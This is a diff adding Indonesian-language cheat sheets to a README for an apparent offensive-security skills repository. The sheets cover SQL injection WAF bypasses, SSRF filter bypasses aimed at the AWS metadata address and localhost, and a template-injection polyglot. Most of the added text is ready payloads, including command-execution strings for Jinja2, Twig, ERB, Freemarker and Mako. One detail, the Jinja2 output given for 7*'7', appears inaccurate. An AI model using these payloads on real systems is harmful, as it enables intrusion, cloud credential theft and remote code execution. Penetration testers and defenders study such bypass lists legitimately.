@@ -427,6 +427,88 @@ GET /public/../admin
 
 ---
 
+
+## 🔥 SQLi WAF Bypass Cheat Sheet
+
+*Filter nangkep `UNION SELECT`? Variasikan — satu filter, puluhan bentuk.*
+
+```sql
+/* space */       ' UNION/**/SELECT ...         /**/ instead of space
+/* unicode */     %u0027  %uff07                (IIS unicode normalization)
+/* double-enc */  1%2527                         parser 1 decode %27, parser 2 lihat quote
+/* chunked */     Transfer-Encoding: chunked     body inspection skip
+/* keyword */     SeLeCt  sElEcT  /*!50000SELECT*/  (MySQL version comment)
+/* function */    substring() → mid() → substr() → left()
+                  @@version → version() → sqlite_version()
+/* concat */      CONCAT() → CONCAT_WS() → 'a' 'b' (MySQL implicit) → || (Postgres)
+/* HPP */         ?id=1&id=UNION&id=SELECT       (parser first vs last beda)
+/* quote-esc */   ' → %27 → %27%27 → \'          (escaping ≠ filter)
+```
+
+**Negative control:** versi inert (`AND 1=2` ↔ `AND 1=1`) tetap harus membedakan — kalau keduanya sama responsnya, lu ngeliat cache, bukan injection.
+
+---
+
+## 🔥 SSRF Filter Bypass Cheat Sheet
+
+*Blocklist `169.254.169.254` dan `localhost`? Ratusan bentuk address lain:*
+
+```
+# AWS metadata — bentuk alternatif
+169.254.169.254   → 169.254.169.254.nip.io
+                  → 0x00a9fea9fe  (hex)
+                  → 425.517.425.517 (integer)
+                  → 2852039166    (decimal)
+                  → 0xA9.0xFE.0xA9.0xFE (hex-dotted)
+                  → http://[::ffff:169.254.169.254]  (IPv6-mapped)
+
+# localhost alternatif
+localhost → 127.1 / 127.0.1 / 0 / 0.0.0.0 / [::1] / ①②⑦.0.0.① (unicode digit)
+
+# DNS rebinding
+<subdomain>.rebind.it / 1u.ms — resolve ke internal di query kedua
+
+# Parser confusion
+http://target.com@169.254.169.254/  (@ → userinfo trick)
+http://169.254.169.254#@target.com/ (fragment after #)
+http://target.com%2f%2e%2e%2f169.254.169.254 (path confusion)
+
+# Redirect chain
+host redirect yang diizinkan → 302 ke metadata (kalau follow_redirects on)
+```
+
+**Attribute attribution:** satu subdomain OOB unik per parameter — kalau gak, callback masuk gak bisa di-attribut-kan. Re-check DNS setelah 60 detik (cache bikin false positive). Depth lengkap: [`skills/ssrf-cloud-deepdive`](skills/ssrf-cloud-deepdive/)
+
+---
+
+## 🔥 SSTI Polyglot Cheat Sheet
+
+*Gak tau engine-nya? Kirim satu string yang mengandung semua probe, baca output mana yang ter-calculate:*
+
+```
+{{7*7}}${7*7}<%= 7*7 %>#{7*7}${{7*7}}{7*7} [[7*7]]
+```
+
+| Output di response | Engine |
+|---|---|
+| `4949...` di posisi `{{7*7}}` | Jinja2 / Twig / Pebble — differ via `{{7*'7'}}` → **7777 = Jinja2, 49 = Twig** |
+| `${7*7}` → 49 | JSP EL / Freemarker / Mako / Velocity — cek `#{7*7}` juga |
+| `<%= 7*7 %>` → 49 | ERB (Ruby) |
+| `{7*7}` → 49 | Smarty (PHP) |
+| Semua echo mentah | bukan SSTI — cek content-type / WAF rewriting |
+
+**RCE next-step per engine:**
+```python
+# Jinja2: ''.__class__.__mro__[1].__subclasses__() → cari Popen subclass
+# Twig:   ['id']|map('system')|join
+# ERB:    <%= `id` %>
+# Freemarker: <#assign ex='freemarker.template.utility.Execute'?new()>${ex('id')}
+# Mako:   ${__import__('os').popen('id').read()}
+```
+
+**Negative control:** `{{8*7}}` harus balikin 56 — kalau masih 49, lu ngelihat echo statis, bukan eksekusi. Depth: [`skills/rce-anything`](skills/rce-anything/)
+
+---
 ## 🧩 Cara Kerja Tiap Skill
 
 Setiap `SKILL.md` punya struktur yang sama, dipaksa sama:
